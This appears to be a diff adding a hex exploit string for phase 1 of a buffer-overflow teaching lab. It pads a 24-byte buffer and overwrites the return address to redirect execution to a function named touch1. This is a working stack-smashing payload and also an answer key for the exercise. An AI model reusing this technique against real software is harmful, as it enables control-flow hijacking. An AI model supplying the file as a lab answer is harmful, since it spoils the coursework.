@@ -1,0 +1,8 @@
+/* Phase 1: Overflow buffer and return to touch1 */
+/* Buffer size: 24 bytes (0x18), then return address */
+/* touch1 address: 0x555555555c87 */
+
+00 00 00 00 00 00 00 00   /* padding bytes 1-8 */
+00 00 00 00 00 00 00 00   /* padding bytes 9-16 */
+00 00 00 00 00 00 00 00   /* padding bytes 17-24 */
+87 5c 55 55 55 55 00 00   /* return address: touch1 */
